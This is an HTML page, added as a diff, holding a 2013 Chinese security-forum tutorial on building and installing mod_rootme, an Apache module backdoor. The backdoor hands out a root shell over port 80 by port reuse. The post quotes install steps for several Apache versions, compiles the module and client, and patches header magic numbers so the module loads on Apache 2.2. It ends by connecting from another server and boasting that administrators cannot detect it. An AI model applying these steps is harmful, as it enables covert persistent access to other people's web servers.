@@ -1,0 +1,314 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>那些年系列 0x02---基于端口复用的apache后门的调试与使用</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>那些年系列 0x02---基于端口复用的apache后门的调试与使用</h1>
+
+<div class="meta">
+
+作者：小飞不会飞
+
+<br>
+
+发布时间：2013-02-24 23:52:30
+
+<br>
+
+浏览：9242
+
+&nbsp;&nbsp;
+
+评论：31
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">那些年系列 0x02---基于端口复用的apache后门的调试与使用</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-02-24 23:52:30</span>
+<span class="meta_comments"><a href="articles-22127.html#comments">31</a></span>
+                        <span class="meta_author"><a href="members-profile-6181.html" title="小飞不会飞" rel="author" class="article-meta-data"><i class="fa fa-user"></i>小飞不会飞</a></span>
+                        <span class="meta_eyes">9242</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+【*】作者:小飞 <br>
+【*】QQ 5119187 <br>
+<br>
+此为系列教材，分为三个部分<br>
+<br>
+0x01---后门隐藏技术的攻与防<br>
+<br>
+0x02---基于端口复用的apache模块后门 mod_rootme的调试与使用<br>
+<br>
+0x03---LKM rootkit的编译与使用<br>
+<br>
+<br>
+-----------------------------------------------<br>
+0x02---基于端口复用的apache模块后门 mod_rootme的调试与使用<br>
+<br>
+<br>
+这是一个apache的模块化后门，mod_rootme<br>
+以pipe的方式获得shell，支持tty <br>
+确定是有个so文件 进程 不能隐藏 <br>
+不过咱们有LKM rootkit<br>
+<br>
+<br>
+<br>
+首先我们来看看后门作者的README<br>
+反正每个软件的readme我都是好好读的！<div id="code0"><pre><code class="php">-=[ Target: Apache 1.3.x (Debian) ]=-<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# make &lt;system&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# cp mod_rootme.so /usr/lib/apache/1.3/<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# vi /etc/apache/httpd.conf (or modules.conf)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;[...]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LoadModule rootme_module /usr/lib/apache/1.3/mod_rootme.so<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# apachectl restart<br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;-=[ Target: Apache 1.3.x (local ) ]=-<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# make &lt;system&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# cp mod_rootme.so /usr/local/apache/libexec/<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# vi /usr/local/apache/conf/httpd.conf<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;[...]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LoadModule rootme_module&nbsp; &nbsp;&nbsp; &nbsp;libexec/mod_rootme.so<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;[...]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;AddModule mod_rootme.c<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# /usr/local/apache/bin/apachectl restart<br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;-=[ Target: Apache 2.0.x (Debian) ]=-<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# make &lt;system&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# cp mod_rootme2.so /usr/lib/apache2/modules/<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# cat &gt; /etc/apache2/mods-enabled/rootme2.load<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LoadModule rootme2_module /usr/lib/apache2/modules/mod_rootme2.so<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;^D<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# apache2ctl stop; apache2ctl start<br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;-=[ Target: Apache 2.0.x (local ) ]=-<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# make &lt;system&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# cp mod_rootme2.so /usr/local/apache2/modules/<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# vi /usr/local/apache2/conf/httpd.conf<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;[...]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LoadModule rootme2_module modules/mod_rootme2.so<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# PATH=/usr/local/apache2/bin:$PATH; export PATH<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# apachectl stop; apachectl start<br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;-=[ Target: Apache 2.2.x (Debian) ]=-<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# make &lt;system&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# cp mod_rootme22.so /usr/lib/apache2/modules/<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# cat &gt; /etc/apache2/mods-enabled/rootme22.load<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LoadModule rootme2_module /usr/lib/apache2/modules/mod_rootme22.so<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;^D<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# apache2ctl stop; apache2ctl start<br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;-=[ Target: Apache 2.2.x (local ) ]=-<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# make &lt;system&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# cp mod_rootme22.so /usr/local/apache2/modules/<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# vi /usr/local/apache2/conf/httpd.conf<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;[...]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;LoadModule rootme2_module modules/mod_rootme22.so<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# PATH=/usr/local/apache2/bin:$PATH; export PATH<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# apachectl stop; apachectl start</code></pre></div>首先<br>
+看看httpd的目录<div id="code1"><pre><code class="php">root@maf!x:/var/opt$ find&nbsp;&nbsp;/&nbsp;&nbsp;-name&nbsp;&nbsp;httpd.conf<br>
+/data/httpd.conf<br>
+/etc/httpd/conf/httpd.conf</code></pre></div>和版本<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1302/1302242349c976b724c653d13a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1302/1302242349c976b724c653d13a.jpg" class="size-full visible animated" width="412px"></a></div><br>
+恩既然是2.2.3的<br>
+就按照上面的来吧<div id="code2"><pre><code class="php">root@maf!x:/tmp$ ls<br>
+2.6.18-164&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; red&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;yoco_bc<br>
+mod_rootme-0.4.tar.gz&nbsp;&nbsp;suterusu.tar.gz&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;yoco_bc.c<br>
+nc&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;uscreens<br>
+root@maf!x:/tmp$ tar zxf&nbsp;&nbsp;mod_rootme-0.4.tar.gz<br>
+root@maf!x:/tmp$ cd mod_rootme-0.4<br>
+root@maf!x:/tmp/mod_rootme-0.4$ ls<br>
+Makefile&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;client.exe&nbsp; &nbsp;&nbsp; &nbsp;httpd22.h&nbsp; &nbsp;&nbsp; &nbsp; mod_rootme22.c<br>
+Makefile32&nbsp; &nbsp;&nbsp; &nbsp;httpd13.h&nbsp; &nbsp;&nbsp; &nbsp; mod_rootme.c&nbsp; &nbsp; mrm_client.c<br>
+README.txt&nbsp; &nbsp;&nbsp; &nbsp;httpd20.h&nbsp; &nbsp;&nbsp; &nbsp; mod_rootme2.c&nbsp; &nbsp;mrm_server.h<br>
+root@maf!x:/tmp/mod_rootme-0.4$ make linux<br>
+gcc -s -fPIC -shared mod_rootme.c&nbsp;&nbsp;-o mod_rootme.so&nbsp;&nbsp;-lutil -DLINUX<br>
+gcc -s -fPIC -shared mod_rootme2.c -o mod_rootme2.so -lutil -DLINUX<br>
+gcc -s -fPIC -shared mod_rootme22.c -o mod_rootme22.so -lutil -DLINUX<br>
+gcc -s mrm_client.c -o client</code></pre></div>然后<div id="code3"><pre><code class="php">root@maf!x:/etc/httpd/conf$ cp httpd.conf httpd.conf.bak<br>
+root@maf!x:/etc/httpd/conf$ vi httpd.conf</code></pre></div>在里面<br>
+添加LoadModule rootme22_module modules/mod_rootme22.so<br>
+<br>
+<br>
+<br>
+<br>
+然后保存 重启httpd服务<br>
+谁知道，报错了- -<div id="code4"><pre><code class="php">root@maf!x:/tmp/mod_rootme-0.4$ service httpd restart<br>
+&amp;#205;&amp;#163;&amp;#214;&amp;#185; httpd&amp;#163;&amp;#186;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;[&amp;#200;·&amp;#182;¨]<br>
+&amp;#198;&amp;#244;&amp;#182;&amp;#175; httpd&amp;#163;&amp;#186;httpd: Syntax error on line 200 of /etc/httpd/conf/httpd.conf: API module structure `rootme22_module' in file /etc/httpd/modules/mod_rootme22.so is garbled - perhaps this is not an Apache module DSO?</code></pre></div>不识别mod_rootme22.so这货？<br>
+<br>
+<br>
+<br>
+于是到处找文章<br>
+发现某群黑阔博客上面也有一篇介绍这个软件的文章<br>
+看半天没看懂。。。（是我太笨吧）<br>
+不过下面他引用的文档我看了下<br>
+终于懂了 文章如下<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.nowamagic.net%2Flibrarys%2Fveda%2Fdetail%2F1293" target="_blank">http://www.nowamagic.net/librarys/veda/detail/1293</a><br>
+<br>
+<br>
+就是magic字段错了<br>
+于是我们在找到mod22的那个配置文件<br>
+http22.h<br>
+看下里面的声明<div id="code5"><pre><code class="cpp">#define MODULE_MAGIC_NUMBER_MAJOR 20020903<br>
+#define MODULE_MAGIC_NUMBER_MINOR 7<br>
+<br>
+#define MODULE_MAGIC_COOKIE 0x41503230UL</code></pre></div>而2.2其实应该是这样的<br>
+#define MODULE_MAGIC_COOKIE 0x41503232UL <br>
+<br>
+看到后激动啊<br>
+速度改掉httpd22.h<br>
+然后重新make cp<br>
+再重启服务<br>
+service httpd restart<br>
+<br>
+<br>
+<br>
+你妹。。还是报错<br>
+不过报错内容不一样了<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1302/1302242349dc8aa67fc3f08859.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1302/1302242349dc8aa67fc3f08859.jpg" class="size-full visible animated" width="480px"></a></div><br>
+ok这次我看懂了<br>
+又是改参数<br>
+改完了应该是这样的<div id="code6"><pre><code class="cpp">#define MODULE_MAGIC_NUMBER_MAJOR 20051115<br>
+#define MODULE_MAGIC_NUMBER_MINOR 7<br>
+<br>
+#define MODULE_MAGIC_COOKIE 0x41503232UL</code></pre></div>然后 make cp restart<br>
+终于没报错了！！！<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1302/1302242349f451d184fa5ed8b2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1302/1302242349f451d184fa5ed8b2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+然后 用另一台服务器<br>
+利用里面的client连接<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1302/130224234907a6eaede9f0b7b1.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1302/130224234907a6eaede9f0b7b1.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+ok成功连上<br>
+ 通信都在80端口 <br>
+管理你无力了吧<br>
+<br>
+文章有关附件<br>
+ mod_rootme【原版】<br>
+-------------------------------------------------------------------------<br>
+<br>
+文章难免会有错误，希望给位积极指出，进行讨论<br>
+<br>
+同时 刚刚接触linux内核的我还有几个问题有待解决<br>
+希望有时间的大牛能参与文章的编写和完善<br>
+帮解决下有关lkm rootkit几个问题面的声明<br>
+<br>
+---------------------本人上学去了 最后一篇文章可能晚点</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Wireless-articles.html">手机无线</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/61/81_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6181.html"><span>小飞不会飞</span></a><span class="posts">22篇文章</span><span class="posts">361篇回复</span><span class="verify"><img src="/images/certification.png" alt="武汉大学 信息安全专业 学生" title="武汉大学 信息安全专业 学生"></span>
+        <p><span class="vcard author"><span class="fn">离校学生</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
